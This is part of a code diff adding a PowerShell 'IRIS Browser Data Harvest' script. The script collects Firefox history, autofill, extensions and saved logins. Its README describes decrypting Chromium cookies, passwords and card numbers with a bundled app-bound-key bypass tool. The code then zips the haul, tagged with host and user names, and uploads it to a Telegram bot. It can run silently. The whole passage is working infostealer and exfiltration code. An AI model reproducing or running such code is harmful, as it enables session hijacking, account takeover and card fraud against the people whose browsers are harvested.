+      Write-JsonFile (Join-Path $Dest "bookmarks.json") $bookmarks.ToArray()
+      $stats.bookmarks = $bookmarks.Count
+
+      $dlRows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 5000 -Sql @"
+SELECT p.url AS source, a.content AS target, a.dateAdded AS date_added
+FROM moz_annos a
+JOIN moz_anno_attributes t ON a.anno_attribute_id = t.id
+JOIN moz_places p ON a.place_id = p.id
+WHERE t.name = 'downloads/destinationFileURI'
+ORDER BY a.dateAdded DESC
+"@
+      $downloads = New-Object System.Collections.Generic.List[object]
+      foreach ($d in $dlRows) {
+        $downloads.Add([pscustomobject]@{
+          source = $d.source
+          target = $d.target
+          start_time = (ConvertFrom-UnixMicroTimeIso $d.date_added)
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "downloads.json") $downloads.ToArray()
+      $stats.downloads = $downloads.Count
+    } catch {
+      Write-Log "    Firefox history export failed: $($_.Exception.Message)"
+    } finally {
+      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+
+  $formSrc = Join-Path $SrcDir "formhistory.sqlite"
+  if (Test-Path -LiteralPath $formSrc) {
+    $db = Copy-DbForRead $formSrc
+    try {
+      $rows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 5000 -Sql @"
+SELECT fieldname, value, timesUsed, firstUsed, lastUsed
+FROM moz_formhistory
+ORDER BY timesUsed DESC
+"@
+      $autofill = New-Object System.Collections.Generic.List[object]
+      foreach ($r in $rows) {
+        $autofill.Add([pscustomobject]@{
+          field = $r.fieldname; value = $r.value; count = $r.timesUsed
+          date_last_used = (ConvertFrom-UnixMicroTimeIso $r.lastUsed)
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "autofill.json") $autofill.ToArray()
+      $stats.autofill = $autofill.Count
+    } catch {
+      Write-Log "    Firefox autofill export failed: $($_.Exception.Message)"
+    } finally {
+      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+
+  $extSrc = Join-Path $SrcDir "extensions.json"
+  if (Test-Path -LiteralPath $extSrc) {
+    try {
+      $extJson = Get-Content -LiteralPath $extSrc -Raw -Encoding UTF8 | ConvertFrom-Json
+      $list = New-Object System.Collections.Generic.List[object]
+      foreach ($addon in @($extJson.addons)) {
+        if ($null -eq $addon) { continue }
+        $list.Add([pscustomobject]@{
+          id      = $addon.id
+          name    = if ($addon.defaultLocale) { $addon.defaultLocale.name } else { $addon.id }
+          version = $addon.version
+          type    = $addon.type
+          active  = [bool]$addon.active
+          path    = $addon.path
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "extensions.json") $list.ToArray()
+      $stats.extensions = @($list | Where-Object { $_.active }).Count
+    } catch {
+      Write-Log "    Firefox extension export failed: $($_.Exception.Message)"
+    }
+  }
+
+  $loginsSrc = Join-Path $SrcDir "logins.json"
+  if (Test-Path -LiteralPath $loginsSrc) {
+    try {
+      $logins = Get-Content -LiteralPath $loginsSrc -Raw -Encoding UTF8 | ConvertFrom-Json
+      $list = New-Object System.Collections.Generic.List[object]
+      foreach ($login in @($logins.logins)) {
+        if ($null -eq $login) { continue }
+        $list.Add([pscustomobject]@{
+          hostname        = $login.hostname
+          formSubmitURL   = $login.formSubmitURL
+          httpRealm       = $login.httpRealm
+          usernameField   = $login.usernameField
+          passwordField   = $login.passwordField
+          timesUsed       = $login.timesUsed
+          timeLastUsed    = (ConvertFrom-UnixMicroTimeIso $login.timeLastUsed)
+          timeCreated     = (ConvertFrom-UnixMicroTimeIso $login.timeCreated)
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "passwords.json") $list.ToArray()
+      $stats.passwords = $list.Count
+    } catch {
+      Write-Log "    Firefox login export failed: $($_.Exception.Message)"
+    }
+  }
+
+  return $stats
+}
+
+foreach ($ff in $ffProfiles) {
+  $dest = Join-Path (Join-Path $stageDir $ff.family) $ff.profile
+  if (-not (Test-Path -LiteralPath $dest)) { continue }
+  try {
+    $stats = Export-FirefoxProfileData -Family $ff.family -Profile $ff.profile -SrcDir $ff.dir -Dest $dest
+    $folder = "$($ff.family)/$($ff.profile)"
+    foreach ($k in $stats.Keys) { Set-ProfileStat -Folder $folder -Name $k -Value $stats[$k] }
+    Write-Log ("  {0}/{1}: history {2}, bookmarks {3}, downloads {4}, autofill {5}, extensions {6}, logins {7}" -f `
+      $ff.family, $ff.profile, $stats.history, $stats.bookmarks, $stats.downloads, $stats.autofill, $stats.extensions, $stats.passwords)
+  } catch {
+    Write-Log "  $($ff.family)/$($ff.profile) extra data failed: $($_.Exception.Message)"
+  }
+}
+
+# ---------------------------------------------------------------------------
+# README + manifest + zip
+# ---------------------------------------------------------------------------
+
+$stamp = Get-Date -Format "yyyyMMdd-HHmmss"
+$safeHost = ($env:COMPUTERNAME -replace "[^A-Za-z0-9._-]", "_")
+$zipName = "IRIS-COOKIES_${safeHost}_${stamp}.zip"
+$zipPath = Join-Path $env:TEMP $zipName
+
+$readme = @"
+IRIS Cookie Harvest
+===================
+Host:      $env:COMPUTERNAME
+User:      $env:USERNAME
+Collected: $(Get-Date -Format "yyyy-MM-dd HH:mm:ss")
+
+What is in here
+---------------
+Each browser/profile folder has:
+  cookies.txt      Netscape cookie file (import this into IRIS)
+  cookies.json     Same cookies as Playwright/IRIS JSON
+  cookies.raw.json Original ChromElevator JSON (Chromium only)
+  cookies.sqlite   Raw Firefox cookie DB (Firefox only)
+  history.json     Browsing history (url, title, visits, last visit)
+  downloads.json   Download history
+  bookmarks.json   Bookmarks as a flat list
+  autofill.json    Saved form/address autofill values
+  cards.json       Credit/debit cards, decrypted where possible
+  addresses.json   Saved addresses (Chromium)
+  extensions.json  Installed extensions with name, version, enabled flag
+  passwords.json   Decrypted passwords (Chromium) / encrypted logins (Firefox)
+  passwords.csv    Spreadsheet form of the Chromium passwords
+  tokens.json      Decrypted tokens (Chromium, if present)
+  data/            Raw browser stores (History, Web Data, Bookmarks,
+                   Preferences, Login Data, Local Storage, Session Storage,
+                   Extensions, places.sqlite, key4.db, ...)
+
+How to import into IRIS
+-----------------------
+1. Open IRIS -> Profiles -> Create Profile (or edit an existing profile).
+2. Open the "Cookies" tab.
+3. Click "Choose IRIS harvest zip", pick this zip, choose the browser/profile,
+   then Save. Cookies, history, bookmarks, autofill, cards, extensions and
+   local storage are applied before the first launch.
+   You can also import a single cookies.txt / cookies.json with the file
+   picker in the same tab.
+
+The cookies are tied to the site, not to the browser. Pick the profile whose
+cookies match the account/session you want to open.
+
+Notes
+-----
+* Chromium cookies, passwords and card numbers were decrypted with the
+  bundled ChromElevator v0.20.0 (MIT, Alexander 'xaitax' Hagenah), including
+  Chrome 127+ app-bound v20 values. It runs a suspended copy of the installed
+  browser; your open browser windows are left alone.
+* Card numbers and passwords are also decrypted directly from Web Data /
+  Login Data with the app-bound key ChromElevator prints (AES-256-GCM).
+* Chromium browsers (Edge, Chrome/Edge Beta/Dev/Canary, Brave, Vivaldi,
+  Opera, Opera GX, Yandex, Thorium, Chromium, SRWare Iron and more) are read
+  natively from their own Local State key; only profiles with a cookie
+  database are listed.
+* Firefox cookies are read from cookies.sqlite (unencrypted). Firefox logins
+  are copied raw (logins.json + key4.db) because Firefox uses NSS.
+* Large extensions (over 8 MB each, 25 MB total) are listed but not copied.
+* IndexedDB is not included by default to keep the archive small.
+* Opera/Vivaldi/Yandex and other Chromium forks are read natively by this
+  script instead of ChromElevator.
+
+ChromElevator output:
+$(($script:LogLines | Where-Object { $_ -match "ChromElevator|Chromium|Firefox|Workspace" }) -join "`r`n")
+"@
+Write-TextFile (Join-Path $stageDir "README.txt") $readme
+
+$totals = [ordered]@{
+  cookies = $totalCookies; history = 0; bookmarks = 0; downloads = 0
+  autofill = 0; cards = 0; addresses = 0; extensions = 0; passwords = 0
+}
+foreach ($row in $summary) {
+  foreach ($k in @("history", "bookmarks", "downloads", "autofill", "cards", "addresses", "extensions", "passwords")) {
+    if ($null -ne $row[$k]) { $totals[$k] += [int]$row[$k] }
+  }
+}
+
+$manifest = [ordered]@{
+  tool         = "IRIS Browser Data Harvest"
+  version      = "2.0"
+  hostname     = $env:COMPUTERNAME
+  user         = $env:USERNAME
+  collectedAt  = (Get-Date).ToString("o")
+  totals       = $totals
+  browsers     = $summary
+  chromiumHelper = [ordered]@{
+    name = "ChromElevator"
+    version = "0.20.0"
+    ran = $chromiumOk
+  }
+}
+Write-TextFile (Join-Path $stageDir "manifest.json") (ConvertTo-Json -InputObject $manifest -Depth 8)
+
+if (Test-Path -LiteralPath $chromeLog) {
+  Copy-Item -LiteralPath $chromeLog -Destination (Join-Path $stageDir "chromelevator.log") -Force
+}
+
+Write-Log "Packing $totalCookies cookies from $($summary.Count) profile(s) ..."
+if (Test-Path -LiteralPath $zipPath) { Remove-Item -LiteralPath $zipPath -Force }
+
+# Compress-Archive throws on ZIP-incompatible timestamps (Chrome stores 1601
+# epoch dates in some files). Clamp anything outside 1980..2100 first.
+$minZipDate = [datetime]"1980-01-02"
+$maxZipDate = [datetime]"2099-12-30"
+foreach ($item in @(Get-ChildItem -LiteralPath $stageDir -Recurse -Force -ErrorAction SilentlyContinue)) {
+  try {
+    if ($item.LastWriteTime -lt $minZipDate -or $item.LastWriteTime -gt $maxZipDate) {
+      $item.LastWriteTime = [datetime]"2020-01-01"
+    }
+  } catch {}
+}
+
+try {
+  Compress-Archive -Path (Join-Path $stageDir "*") -DestinationPath $zipPath -CompressionLevel Optimal -Force
+} catch {
+  Write-Log "Compress-Archive failed: $($_.Exception.Message)"
+  Add-Type -AssemblyName System.IO.Compression.FileSystem
+  if (Test-Path -LiteralPath $zipPath) { Remove-Item -LiteralPath $zipPath -Force }
+  [System.IO.Compression.ZipFile]::CreateFromDirectory(
+    $stageDir, $zipPath, [System.IO.Compression.CompressionLevel]::Optimal, $false)
+}
+Write-Log ("Zip: {0} ({1:N0} KB)" -f $zipPath, ((Get-Item -LiteralPath $zipPath).Length / 1KB))
+
+if ($script:ShowProgress) {
+  Write-Host ""
+  Write-Host ("  Profiles: {0}   Cookies: {1}   History: {2}   Bookmarks: {3}   Passwords: {4}   Cards: {5}   Extensions: {6}" -f `
+    $summary.Count, $totals.cookies, $totals.history, $totals.bookmarks, $totals.passwords, $totals.cards, $totals.extensions) -ForegroundColor Green
+  foreach ($row in $summary) {
+    Write-Host ("   - {0}/{1}: {2} cookies, {3} history, {4} bookmarks, {5} passwords" -f `
+      $row.browser, $row.profile, $row.cookies, $row["history"], $row["bookmarks"], $row["passwords"]) -ForegroundColor Gray
+  }
+  Write-Host ""
+}
+
+# ---------------------------------------------------------------------------
+# Telegram upload
+# ---------------------------------------------------------------------------
+
+$uploaded = $false
+if ($NoUpload) {
+  Write-Log "NoUpload set; zip kept at $zipPath"
+} else {
+  if (-not $BotToken) { $BotToken = $env:IRIS_TG_TOKEN }
+  if (-not $ChatId) { $ChatId = $env:IRIS_TG_CHAT }
+  # Only ask when someone is watching. A silent run with no credentials still
+  # builds the zip; it just skips the upload instead of blocking on a hidden
+  # Read-Host prompt.
+  if (-not $BotToken -and $script:ShowProgress) { $BotToken = Read-Host "Telegram bot token" }
+  if (-not $ChatId -and $script:ShowProgress) { $ChatId = Read-Host "Telegram chat id" }
+
+  if (-not $BotToken -or -not $ChatId) {
+    Write-Log "No Telegram credentials; skipping upload. Zip kept at $zipPath"
+    if ($script:ShowProgress) { Write-Host "  No Telegram credentials; zip kept at $zipPath" -ForegroundColor Yellow }
+    $uploaded = $false
+  } else {
+    $uploaded = $true
+  }
+}
+
+if ($uploaded) {
+  Write-Log "Uploading to Telegram ..."
+  try {
+    $curl = Get-Command curl.exe -ErrorAction SilentlyContinue
+    if ($curl) {
+      # A 30+ MB upload can exceed a flaky link's patience; retry once.
+      for ($attempt = 1; $attempt -le 2; $attempt++) {
+        $response = & $curl.Source -sS --max-time 600 --retry 1 --retry-delay 3 `
+          -F "chat_id=$ChatId" `
+          -F "document=@$zipPath" `
+          "https://api.telegram.org/bot$BotToken/sendDocument" 2>&1
+        $responseText = ($response | Out-String).Trim()
+        if ($responseText -match '"ok"\s*:\s*true') { break }
+        if ($attempt -lt 2) { Write-Log "Telegram attempt $attempt failed; retrying ..." }
+      }
+    } else {
+      Add-Type -AssemblyName System.Net.Http
+      $client = New-Object System.Net.Http.HttpClient
+      $form = New-Object System.Net.Http.MultipartFormDataContent
+      $form.Add([System.Net.Http.StringContent]::new($ChatId), "chat_id")
+      $bytes = [IO.File]::ReadAllBytes($zipPath)
+      $content = [System.Net.Http.ByteArrayContent]::new($bytes)
+      $content.Headers.ContentType = [System.Net.Http.Headers.MediaTypeHeaderValue]::Parse("application/zip")
+      $form.Add($content, "document", [IO.Path]::GetFileName($zipPath))
+      $httpResponse = $client.PostAsync("https://api.telegram.org/bot$BotToken/sendDocument", $form).Result
+      $responseText = $httpResponse.Content.ReadAsStringAsync().Result
+      $client.Dispose()
+    }
+
+    $parsed = $null
+    try { $parsed = $responseText | ConvertFrom-Json } catch {}
+    if ($parsed -and $parsed.ok) {
+      Write-Log "Telegram: sent (message_id $($parsed.result.message_id))"
+      if ($script:ShowProgress) { Write-Host "  Sent to Telegram: $($parsed.result.document.file_name)" -ForegroundColor Green }
+    } else {
+      Write-Log "Telegram error: $responseText"
+      if ($script:ShowProgress) {
+        Write-Host "  Telegram upload failed. The zip is still at:" -ForegroundColor Yellow
+        Write-Host "  $zipPath" -ForegroundColor Yellow
+      }
+    }
+  } catch {
+    Write-Log "Telegram upload failed: $($_.Exception.Message)"
+    if ($script:ShowProgress) { Write-Host "  The zip is still at: $zipPath" -ForegroundColor Yellow }
+  }
+}
+
+if (-not $KeepWork) {
+  Remove-Item -LiteralPath $WorkDir -Recurse -Force -ErrorAction SilentlyContinue
+}
+
+# Leave a trail for silent runs: the full log and the path of the last zip.
+try {
+  Write-TextFile -Path (Join-Path $env:TEMP "IRIS-CookieHarvest.log") -Text (($script:LogLines -join "`r`n") + "`r`n")
+  Write-TextFile -Path (Join-Path $env:TEMP "IRIS-CookieHarvest.last") -Text ($zipPath + "`r`n")
+} catch {}
+
+if ($script:ShowProgress) {
+  Write-Host ""
+  Write-Host "  Done. Zip: $zipPath" -ForegroundColor Cyan
+  Write-Host ""
+}
